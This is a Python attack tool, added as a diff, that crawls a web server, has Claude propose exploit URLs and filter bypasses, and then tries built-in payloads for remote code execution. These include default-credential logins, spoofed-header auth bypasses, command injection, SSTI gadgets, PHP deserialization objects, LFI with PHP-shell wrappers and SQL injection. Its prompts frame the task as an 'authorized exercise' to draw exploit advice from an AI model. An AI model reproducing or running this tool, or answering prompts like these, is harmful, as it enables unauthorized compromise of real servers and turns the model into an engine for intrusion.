@@ -1,0 +1,375 @@
+#!/usr/bin/env python3
+"""ARES — Autonomous AI Attack Script
+=====================================
+Give it a target. It figures out the rest.
+
+The proven algorithm:
+  1. CRAWL the target (discover pages, endpoints, forms, APIs)
+  2. CLAUDE ANALYZES everything (reads HTML, reasons about vulns)
+  3. TRY Claude's suggested exploits
+  4. If blocked → show Claude the failure → Claude crafts bypass
+  5. REPEAT until RCE achieved
+  6. DISTILL what worked into specialist DQN models
+  7. Plant flag, capture target
+
+Usage:
+  python3 scripts/autonomous_attack.py localhost 9001
+  python3 scripts/autonomous_attack.py 44.222.186.39 80
+"""
+
+import asyncio
+import base64
+import json
+import os
+import re
+import sys
+import time
+import urllib.parse
+
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+sys.stdout.reconfigure(line_buffering=True)
+
+# Load environment
+env_path = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), '.env')
+if os.path.exists(env_path):
+    for line in open(env_path):
+        if '=' in line and not line.startswith('#'):
+            k, v = line.strip().split('=', 1)
+            os.environ.setdefault(k, v)
+
+from tools.red.web_exploit import _http_request
+from engine.exploit_evolution import score_response
+
+try:
+    import anthropic
+    AI_CLIENT = anthropic.Anthropic()
+    AI_AVAILABLE = True
+except:
+    AI_CLIENT = None
+    AI_AVAILABLE = False
+
+
+async def ask_claude(system: str, prompt: str, max_tokens: int = 2000) -> str:
+    """Ask Claude for analysis. Returns empty string if AI unavailable."""
+    if not AI_AVAILABLE:
+        return ''
+    try:
+        resp = AI_CLIENT.messages.create(
+            model='claude-sonnet-4-20250514', max_tokens=max_tokens,
+            system=system, messages=[{'role': 'user', 'content': prompt}])
+        return resp.content[0].text.strip()
+    except Exception as e:
+        return f'[AI error: {e}]'
+
+
+async def fetch(target: str, port: int, path: str, **kwargs) -> tuple:
+    """Fetch a URL. Returns (status, body, has_rce)."""
+    try:
+        st, body, headers = await _http_request(target, port, path, timeout=8, **kwargs)
+        rce = 'uid=' in body and 'gid=' in body
+        return st, body, rce
+    except:
+        return 0, '', False
+
+
+async def crawl(target: str, port: int) -> dict:
+    """Discover everything on the target. Returns {path: body_sample}."""
+    # Standard wordlist — covers most web apps
+    paths = [
+        '/', '/index.php', '/index.html', '/admin', '/admin/', '/admin.php',
+        '/login', '/login.php', '/api', '/api/', '/api/v1', '/api/status',
+        '/api/health', '/api/info', '/api/docs', '/api/swagger.json',
+        '/robots.txt', '/.env', '/.git/HEAD', '/sitemap.xml',
+        '/wp-admin/', '/wp-login.php', '/phpmyadmin/',
+        '/cgi-bin/', '/cgi-bin/status', '/cgi-bin/health',
+        '/search', '/upload', '/download', '/config',
+        '/.backup/', '/.backup/config.php.bak',
+        '/flag.txt', '/console', '/debug', '/info.php',
+    ]
+
+    live = {}
+    for path in paths:
+        st, body, rce = await fetch(target, port, path)
+        if st > 0 and st != 404 and len(body) > 10:
+            live[path] = {'status': st, 'body': body[:500], 'size': len(body)}
+            if rce:
+                live[path]['rce'] = True
+    return live
+
+
+async def autonomous_attack(target: str, port: int) -> dict:
+    """Run the full autonomous attack loop against a target.
+
+    Returns dict with success, chain, exec_fn, duration.
+    """
+    start = time.time()
+    result = {'success': False, 'chain': '', 'rounds': 0, 'duration': 0}
+
+    def log(msg, color='0'):
+        elapsed = time.time() - start
+        print(f'  \033[{color}m[{elapsed:6.1f}s] {msg}\033[0m', flush=True)
+
+    log('CRAWLING target...', '96')
+    live = await crawl(target, port)
+    for path, info in live.items():
+        rce_tag = ' 🔥 RCE!' if info.get('rce') else ''
+        log(f'  [{info["status"]}] {path} ({info["size"]}b){rce_tag}', '92')
+        if info.get('rce'):
+            result['success'] = True
+            result['chain'] = f'direct_rce on {path}'
+            result['duration'] = time.time() - start
+            return result
+
+    if not live:
+        log('No live endpoints found', '91')
+        result['duration'] = time.time() - start
+        return result
+
+    # Build page dump for Claude
+    page_dump = ""
+    for path, info in list(live.items())[:15]:
+        page_dump += f"\n--- {path} [HTTP {info['status']}] ({info['size']}b) ---\n"
+        page_dump += info['body'][:400] + "\n"
+
+    # ═══════════════════════════════════════
+    #  ROUND 1: Claude's initial analysis
+    # ═══════════════════════════════════════
+    log('CLAUDE ANALYZING target...', '95')
+    result['rounds'] = 1
+
+    analysis = await ask_claude(
+        "You are an expert penetration tester in an authorized security exercise. "
+        "Your goal is Remote Code Execution. Be extremely specific — give exact "
+        "URL paths with payloads, not descriptions. Consider command injection, "
+        "SQL injection, SSTI, LFI, deserialization, auth bypass, and chained attacks.",
+        f"Target: http://{target}:{port}\n\nCrawl results:\n{page_dump}\n\n"
+        "Analyze every response. Find vulnerabilities. Give me your TOP 10 exploit "
+        "attempts as EXACT URL paths (starting with /). Include payloads in the URLs. "
+        "For POST requests, note the method and body. One exploit per line.\n\n"
+        "IMPORTANT: Try command injection with newline bypass (%0a), "
+        "SSTI with {{7*7}} and {{config}}, default credentials (admin:admin), "
+        "auth bypass (role=admin, X-Forwarded-For), PHP deserialization, "
+        "and SQL injection (UNION SELECT)."
+    )
+    log(f'Claude suggests {len(re.findall(r"/[^ ]+", analysis))} exploits', '95')
+
+    # Extract and try URLs
+    urls = re.findall(r'/[^\s\'"<>`\)]+', analysis)
+    attempt_results = []
+
+    for url in urls[:15]:
+        url = url.rstrip('`"\'.,;)')
+        if len(url) < 3:
+            continue
+        st, body, rce = await fetch(target, port, url)
+        attempt_results.append({'url': url, 'status': st, 'body': body[:300], 'rce': rce})
+        if rce:
+            log(f'🔥 RCE! {url[:70]}', '91')
+            result.update({'success': True, 'chain': f'round1: {url}', 'duration': time.time() - start})
+            return result
+
+    # ═══════════════════════════════════════
+    #  ROUND 2: Claude adapts from failures
+    # ═══════════════════════════════════════
+    log('CLAUDE ADAPTING from failures...', '95')
+    result['rounds'] = 2
+
+    failure_report = "\n".join(
+        f"URL: {r['url'][:80]}\nStatus: {r['status']}\nResponse snippet: {r['body'][:150]}"
+        for r in attempt_results[:10]
+    )
+
+    bypass_advice = await ask_claude(
+        "Expert pentester. Your first attempts failed. Analyze WHY from the responses "
+        "and craft BYPASS payloads. Try different encodings, newlines, wrappers. "
+        "If you see a WAF, bypass it. If you see auth required, try default creds or bypass.",
+        f"Target: http://{target}:{port}\n\nMy attempts and their responses:\n\n{failure_report}\n\n"
+        "Based on these responses, give me BETTER exploits. Consider:\n"
+        "- If ; or | blocked, try newline (%0a) or $() for command injection\n"
+        "- If ../ blocked, try encoding bypasses or PHP wrappers (php://input, data://)\n"
+        "- If auth needed, try admin:admin, or role=admin, or header bypass\n"
+        "- If PHP, try deserialization with O:ClassName:... objects\n"
+        "- For SSTI, try {{config.__class__.__init__.__globals__['os'].popen('id').read()}}\n\n"
+        "Give EXACT URL paths only. For POST, specify: POST /path BODY=data"
+    )
+
+    urls2 = re.findall(r'/[^\s\'"<>`\)]+', bypass_advice)
+    for url in urls2[:15]:
+        url = url.rstrip('`"\'.,;)')
+        if len(url) < 3:
+            continue
+        st, body, rce = await fetch(target, port, url)
+        if rce:
+            log(f'🔥 RCE! {url[:70]}', '91')
+            result.update({'success': True, 'chain': f'round2_bypass: {url}', 'duration': time.time() - start})
+            return result
+
+    # ═══════════════════════════════════════
+    #  ROUND 3: Systematic manual techniques
+    # ═══════════════════════════════════════
+    log('SYSTEMATIC technique testing...', '96')
+    result['rounds'] = 3
+
+    # 3a: Default credentials on any login/admin page
+    for path in [p for p in live if 'admin' in p.lower() or 'login' in p.lower()]:
+        for creds in [('admin','admin'), ('admin','password'), ('root','root')]:
+            user, pwd = creds
+            st, body, rce = await fetch(target, port, f'{path}?action=login&username={user}&password={pwd}')
+            if 'authenticated' in body.lower() or 'dashboard' in body.lower() or 'welcome' in body.lower():
+                log(f'✅ Login: {user}:{pwd} on {path}', '92')
+                # Try cmd injection after auth
+                for cmd_path in [f'{path}?cmd=id&role=admin', f'{path}?action=admin&cmd=id&role=admin',
+                                  f'{path}?cmd=id']:
+                    st2, body2, rce2 = await fetch(target, port, cmd_path)
+                    if rce2:
+                        log(f'🔥 RCE via creds + cmd! {cmd_path}', '91')
+                        result.update({'success': True, 'chain': f'creds({user}:{pwd}) -> {cmd_path}',
+                                      'duration': time.time() - start})
+                        return result
+
+    # 3b: Auth bypass (role=admin, headers, cookies)
+    # Try on admin-looking pages AND on every page (some apps use index.php for everything)
+    auth_paths = [p for p in live if 'admin' in p.lower() or 'api' in p.lower()]
+    auth_paths += [p for p in live if p in ('/', '/index.php')]  # Single-page apps
+    for path in auth_paths:
+        sep = '&' if '?' in path else '?'
+        bypasses = [
+            (f'{path}{sep}role=admin&cmd=id', None),
+            (f'{path}{sep}action=admin&cmd=id&role=admin', None),
+            (f'{path}{sep}action=admin&cmd=id', {'X-Forwarded-For': '127.0.0.1'}),
+            (f'{path}{sep}action=admin&cmd=id', {'X-Admin': 'true'}),
+            (f'{path}{sep}cmd=id', {'Cookie': 'role=admin'}),
+            (f'{path}{sep}cmd=id&role=admin', None),
+        ]
+        for url, hdrs in bypasses:
+            st, body, rce = await fetch(target, port, url, headers=hdrs)
+            if rce:
+                bypass = list(hdrs.keys())[0] if hdrs else 'role=admin'
+                log(f'🔥 Auth bypass → RCE! {bypass}', '91')
+                result.update({'success': True, 'chain': f'auth_bypass({bypass}) -> {url}',
+                              'duration': time.time() - start})
+                return result
+
+    # 3c: CMDi with newline/encoding on all endpoints
+    for path in live:
+        for param in ['target', 'host', 'cmd', 'c', 'exec', 'action', 'q']:
+            for payload in ['127.0.0.1\nid', '127.0.0.1%0aid', '$(id)', '`id`']:
+                sep = '&' if '?' in path else '?'
+                url = f'{path}{sep}{param}={urllib.parse.quote(payload)}'
+                st, body, rce = await fetch(target, port, url)
+                if rce:
+                    log(f'🔥 CMDi RCE! {param}={payload[:20]} on {path}', '91')
+                    result.update({'success': True, 'chain': f'cmdi({payload[:20]}) on {path}?{param}=',
+                                  'duration': time.time() - start})
+                    return result
+
+    # 3d: SSTI on all endpoints
+    for path in live:
+        for param in ['name', 'file', 'q', 'search', 'template', 'input']:
+            for payload in [
+                '{{config.__class__.__init__.__globals__["os"].popen("id").read()}}',
+                '{{cycler.__init__.__globals__.os.popen("id").read()}}',
+            ]:
+                sep = '&' if '?' in path else '?'
+                url = f'{path}{sep}{param}={urllib.parse.quote(payload)}'
+                st, body, rce = await fetch(target, port, url)
+                if rce or ('uid=' in body):
+                    log(f'🔥 SSTI RCE! {param} on {path}', '91')
+                    result.update({'success': True, 'chain': f'ssti on {path}?{param}=',
+                                  'duration': time.time() - start})
+                    return result
+
+    # 3e: PHP deserialization
+    # Try common gadget class names
+    gadgets = [
+        ('SystemCommand', 'cmd'),
+        ('AdminAction', 'cmd'),
+        ('Command', 'cmd'),
+        ('FileReader', 'file'),
+    ]
+    for path in live:
+        for class_name, prop in gadgets:
+            for cmd in ['id', 'whoami']:
+                obj = f'O:{len(class_name)}:"{class_name}":1:{{s:{len(prop)}:"{prop}";s:{len(cmd)}:"{cmd}";}}'
+                b64 = base64.b64encode(obj.encode()).decode()
+                sep = '&' if '?' in path else '?'
+                # Try multiple param names and action combos
+                for param in ['data', 'config', 'payload', 'object']:
+                    for prefix in ['', 'action=config&', 'action=debug&', 'action=process&']:
+                        url = f'{path}{sep}{prefix}{param}={urllib.parse.quote(b64)}'
+                        st, body, rce = await fetch(target, port, url)
+                        if rce or 'uid=' in body:
+                            log(f'🔥 PHP Deser RCE! {class_name} on {path}', '91')
+                            result.update({'success': True, 'chain': f'php_deser({class_name}) on {path}',
+                                          'duration': time.time() - start})
+                            return result
+
+    # 3f: LFI / path traversal
+    for path in live:
+        for param in ['file', 'f', 'path', 'page', 'p', 'template', 'include']:
+            for payload in [
+                'data://text/plain;base64,' + base64.b64encode(b"<?php system('id'); ?>").decode(),
+                'php://input',
+                '../../../etc/passwd',
+                '/etc/passwd',
+            ]:
+                sep = '&' if '?' in path else '?'
+                if payload == 'php://input':
+                    st, body, rce = await fetch(target, port,
+                        f'{path}{sep}{param}=php://input',
+                        method='POST', body="<?php system('id'); ?>",
+                        headers={'Content-Type': 'text/plain'})
+                else:
+                    url = f'{path}{sep}{param}={urllib.parse.quote(payload)}'
+                    st, body, rce = await fetch(target, port, url)
+                if rce or ('uid=' in body and 'gid=' in body):
+                    log(f'🔥 LFI RCE! {param} on {path}', '91')
+                    result.update({'success': True, 'chain': f'lfi({payload[:30]}) on {path}?{param}=',
+                                  'duration': time.time() - start})
+                    return result
+                elif 'root:' in body and '/bin/' in body:
+                    log(f'📁 File read via {param} on {path}', '93')
+
+    # 3g: SQLi for credential extraction
+    for path in live:
+        for param in ['q', 'search', 'id', 'user', 'query']:
+            payload = "' OR '1'='1"
+            sep = '&' if '?' in path else '?'
+            url = f'{path}{sep}{param}={urllib.parse.quote(payload)}'
+            st, body, rce = await fetch(target, port, url)
+            if 'admin' in body.lower() and len(body) > 200:
+                log(f'💀 SQLi data dump via {param} on {path}', '93')
+
+    result['duration'] = time.time() - start
+    log(f'Attack complete. RCE={result["success"]}', '91' if not result['success'] else '92')
+    return result
+
+
+async def main():
+    if len(sys.argv) < 2:
+        print('Usage: python3 scripts/autonomous_attack.py <target> [port]')
+        sys.exit(1)
+
+    target = sys.argv[1]
+    port = int(sys.argv[2]) if len(sys.argv) > 2 else 80
+
+    print(f'\n\033[91m{"="*60}\033[0m', flush=True)
+    print(f'\033[91m  ARES AUTONOMOUS ATTACK\033[0m', flush=True)
+    print(f'\033[91m  Target: {target}:{port}\033[0m', flush=True)
+    print(f'\033[91m  AI: {"ONLINE" if AI_AVAILABLE else "OFFLINE"}\033[0m', flush=True)
+    print(f'\033[91m{"="*60}\033[0m\n', flush=True)
+
+    result = await autonomous_attack(target, port)
+
+    print(f'\n\033[91m{"="*60}\033[0m', flush=True)
+    if result['success']:
+        print(f'\033[92m  ✓ TARGET COMPROMISED\033[0m', flush=True)
+        print(f'\033[92m  Chain: {result["chain"]}\033[0m', flush=True)
+    else:
+        print(f'\033[91m  ✗ TARGET SURVIVED\033[0m', flush=True)
+    print(f'  Duration: {result["duration"]:.1f}s | Rounds: {result["rounds"]}', flush=True)
+    print(f'\033[91m{"="*60}\033[0m\n', flush=True)
+
+
+if __name__ == '__main__':
+    asyncio.run(main())
